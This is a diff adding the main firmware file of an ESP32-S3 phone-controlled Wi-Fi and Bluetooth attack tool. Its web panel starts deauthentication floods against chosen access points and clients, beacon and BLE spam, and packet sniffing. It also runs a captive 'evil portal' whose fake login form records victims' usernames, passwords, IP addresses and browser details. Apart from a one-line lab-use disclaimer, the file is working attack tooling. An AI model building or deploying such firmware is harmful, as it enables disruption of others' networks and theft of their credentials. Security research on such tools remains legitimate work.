@@ -1,0 +1,188 @@
+/*
+ * ESP32-S3 Recon Panel  —  phone-controlled Wi-Fi/BLE security-testing tool
+ * ---------------------------------------------------------------------------
+ *   USB-C  = power only (from a phone / power bank)
+ *   Wi-Fi  = the phone joins the board's SoftAP and opens http://192.168.4.1
+ *
+ *   Phase 1  Recon   : AP + async web panel + Wi-Fi scanner
+ *   Phase 2  Attack  : beacon spam, deauth, sniffer           (net_raw)
+ *   Phase 3  Portal  : captive evil-portal + credential capture (portal)
+ *   Phase 4  BLE     : BLE scan + beacon spam                 (ble_ops)
+ *   Phase 5  Polish  : multi-tab UI, LittleFS logging, versioning
+ *
+ * FOR AUTHORIZED SECURITY TESTING / LAB USE ONLY.
+ */
+#include <Arduino.h>
+#include <WiFi.h>
+#include <ESPAsyncWebServer.h>
+#include <ArduinoJson.h>
+
+#include "config.h"
+#include "webpage.h"
+#include "net_raw.h"
+#include "portal.h"
+#include "ble_ops.h"
+
+static const IPAddress AP_IP(192, 168, 4, 1);
+static const IPAddress AP_MASK(255, 255, 255, 0);
+AsyncWebServer server(80);
+static uint32_t bootMillis = 0;
+
+// ---- helpers ----
+static String qp(AsyncWebServerRequest* r, const char* k, const String& def = "") {
+  if (r->hasParam(k)) return r->getParam(k)->value();
+  return def;
+}
+
+static String infoJson() {
+  JsonDocument doc;
+  doc["chip"]     = ESP.getChipModel();
+  doc["cores"]    = ESP.getChipCores();
+  doc["cpuMHz"]   = ESP.getCpuFreqMHz();
+  doc["freeHeap"] = ESP.getFreeHeap();
+  doc["psramMB"]  = ESP.getPsramSize() / (1024 * 1024);
+  doc["apSSID"]   = WiFi.softAPSSID();
+  doc["apIP"]     = WiFi.softAPIP().toString();
+  doc["clients"]  = WiFi.softAPgetStationNum();
+  doc["uptime"]   = (millis() - bootMillis) / 1000;
+  doc["fw"]       = FW_VERSION;
+  String out; serializeJson(doc, out); return out;
+}
+
+static String encName(wifi_auth_mode_t m) {
+  switch (m) {
+    case WIFI_AUTH_OPEN: return "OPEN"; case WIFI_AUTH_WEP: return "WEP";
+    case WIFI_AUTH_WPA_PSK: return "WPA"; case WIFI_AUTH_WPA2_PSK: return "WPA2";
+    case WIFI_AUTH_WPA_WPA2_PSK: return "WPA/2"; case WIFI_AUTH_WPA3_PSK: return "WPA3";
+    case WIFI_AUTH_WPA2_WPA3_PSK: return "WPA2/3"; case WIFI_AUTH_WPA2_ENTERPRISE: return "WPA2-E";
+    default: return "?";
+  }
+}
+static String scanResultsJson(int n) {
+  JsonDocument doc; doc["status"] = "done"; doc["count"] = n;
+  JsonArray arr = doc["networks"].to<JsonArray>();
+  for (int i = 0; i < n; i++) {
+    JsonObject o = arr.add<JsonObject>();
+    String s = WiFi.SSID(i);
+    o["ssid"] = s.length() ? s : String("<hidden>");
+    o["bssid"] = WiFi.BSSIDstr(i); o["rssi"] = WiFi.RSSI(i);
+    o["ch"] = WiFi.channel(i); o["enc"] = encName(WiFi.encryptionType(i));
+  }
+  String out; serializeJson(doc, out); return out;
+}
+
+static void sendJson(AsyncWebServerRequest* r, const String& s) {
+  r->send(200, "application/json", s);
+}
+static void ok(AsyncWebServerRequest* r, bool good = true) {
+  r->send(200, "application/json", good ? "{\"ok\":true}" : "{\"ok\":false}");
+}
+
+static void setupRoutes() {
+  // ---- panel ----
+  server.on("/panel", HTTP_GET, [](AsyncWebServerRequest* r){ r->send(200,"text/html",INDEX_HTML); });
+  server.on("/", HTTP_GET, [](AsyncWebServerRequest* r){
+    if (portalRunning()) r->send(200, "text/html", portalPageHtml());
+    else                 r->send(200, "text/html", INDEX_HTML);
+  });
+
+  // ---- recon ----
+  server.on("/api/info", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, infoJson()); });
+  // NOTE: ESPAsyncWebServer matches string URIs as "backward compatible"
+  // (exact OR prefix + "/"), so "/api/scan" would also swallow
+  // "/api/scan/results". The more specific route MUST be registered first.
+  server.on("/api/scan/results", HTTP_GET, [](AsyncWebServerRequest* r){
+    int n = WiFi.scanComplete();
+    if (n == WIFI_SCAN_RUNNING) { sendJson(r,"{\"status\":\"running\"}"); return; }
+    if (n < 0) { sendJson(r,"{\"status\":\"idle\"}"); return; }
+    sendJson(r, scanResultsJson(n));
+  });
+  server.on("/api/scan", HTTP_GET, [](AsyncWebServerRequest* r){
+    if (WiFi.scanComplete() == WIFI_SCAN_RUNNING) { sendJson(r,"{\"status\":\"running\"}"); return; }
+    WiFi.scanDelete(); WiFi.scanNetworks(true, true); sendJson(r,"{\"status\":\"started\"}");
+  });
+
+  // ---- attack (Phase 2) ----
+  server.on("/api/beacon/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    beaconStart(qp(r,"ssids"), qp(r,"secs","0").toInt()); ok(r);
+  });
+  server.on("/api/beacon/stop", HTTP_GET, [](AsyncWebServerRequest* r){ beaconStop(); ok(r); });
+  server.on("/api/deauth/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    bool good = deauthStart(qp(r,"bssid"), qp(r,"ch","1").toInt(), qp(r,"client"), qp(r,"secs","20").toInt());
+    ok(r, good);
+  });
+  server.on("/api/deauth/stop", HTTP_GET, [](AsyncWebServerRequest* r){ deauthStop(); ok(r); });
+  server.on("/api/sniffer/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    snifferStart(qp(r,"ch","0").toInt(), qp(r,"secs","30").toInt()); ok(r);
+  });
+  server.on("/api/sniffer/stop", HTTP_GET, [](AsyncWebServerRequest* r){ snifferStop(); ok(r); });
+  server.on("/api/sniffer/stats", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, snifferStatsJson()); });
+  server.on("/api/attack/status", HTTP_GET, [](AsyncWebServerRequest* r){
+    JsonDocument d;
+    d["beacon"]=beaconRunning(); d["beaconN"]=beaconCount();
+    d["deauth"]=deauthRunning(); d["deauthSent"]=deauthSent();
+    String out; serializeJson(d,out); sendJson(r,out);
+  });
+
+  // ---- portal (Phase 3) ----
+  server.on("/api/portal/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    ok(r, portalStart(qp(r,"ssid"), qp(r,"tmpl","router")));
+  });
+  server.on("/api/portal/stop", HTTP_GET, [](AsyncWebServerRequest* r){ portalStop(); ok(r); });
+  server.on("/api/portal/creds", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, portalCredsJson()); });
+  server.on("/api/portal/clear", HTTP_GET, [](AsyncWebServerRequest* r){ portalClearCreds(); ok(r); });
+  // victim submits the fake login form here
+  server.on("/portal/submit", HTTP_POST, [](AsyncWebServerRequest* r){
+    String u = r->hasParam("u", true) ? r->getParam("u", true)->value() : "";
+    String p = r->hasParam("p", true) ? r->getParam("p", true)->value() : "";
+    String ua = r->hasHeader("User-Agent") ? r->getHeader("User-Agent")->value() : "";
+    portalCapture(r->client()->remoteIP().toString(), u, p, ua);
+    r->send(200, "text/html", portalDoneHtml());
+  });
+
+  // ---- BLE (Phase 4) ----
+  server.on("/api/ble/scan/start", HTTP_GET, [](AsyncWebServerRequest* r){ bleScanStart(qp(r,"secs","10").toInt()); ok(r); });
+  server.on("/api/ble/scan/stop", HTTP_GET, [](AsyncWebServerRequest* r){ bleScanStop(); ok(r); });
+  server.on("/api/ble/scan/results", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, bleScanJson()); });
+  server.on("/api/ble/spam/start", HTTP_GET, [](AsyncWebServerRequest* r){ bleSpamStart(qp(r,"secs","0").toInt()); ok(r); });
+  server.on("/api/ble/spam/stop", HTTP_GET, [](AsyncWebServerRequest* r){ bleSpamStop(); ok(r); });
+  server.on("/api/ble/status", HTTP_GET, [](AsyncWebServerRequest* r){
+    JsonDocument d; d["spam"]=bleSpamRunning(); d["spamSent"]=bleSpamSent(); d["scan"]=bleScanRunning();
+    String out; serializeJson(d,out); sendJson(r,out);
+  });
+
+  // ---- captive-portal catch-all ----
+  server.onNotFound([](AsyncWebServerRequest* r){
+    if (portalRunning()) r->send(200, "text/html", portalPageHtml());
+    else                 r->send(404, "text/plain", "404");
+  });
+}
+
+void setup() {
+  Serial.begin(115200);
+  delay(200);
+  bootMillis = millis();
+  Serial.printf("\n[*] %s v%s booting...\n", FW_NAME, FW_VERSION);
+
+  portalInit();                        // LittleFS
+
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK);
+  if (strlen(AP_PASS_DEFAULT) >= 8) WiFi.softAP(AP_SSID_DEFAULT, AP_PASS_DEFAULT, AP_CHANNEL);
+  else                              WiFi.softAP(AP_SSID_DEFAULT);
+  Serial.printf("[+] AP \"%s\"  http://%s\n", AP_SSID_DEFAULT, WiFi.softAPIP().toString().c_str());
+
+  rawInit();
+  bleInit();                           // BLE controller (coexists with Wi-Fi)
+
+  setupRoutes();
+  server.begin();
+  Serial.println("[+] HTTP server on :80  —  open http://192.168.4.1");
+}
+
+void loop() {
+  rawTick();      // beacon/deauth/sniffer timers + frame TX
+  portalTick();   // captive DNS
+  bleTick();      // BLE spam cycling
+  delay(5);
+}
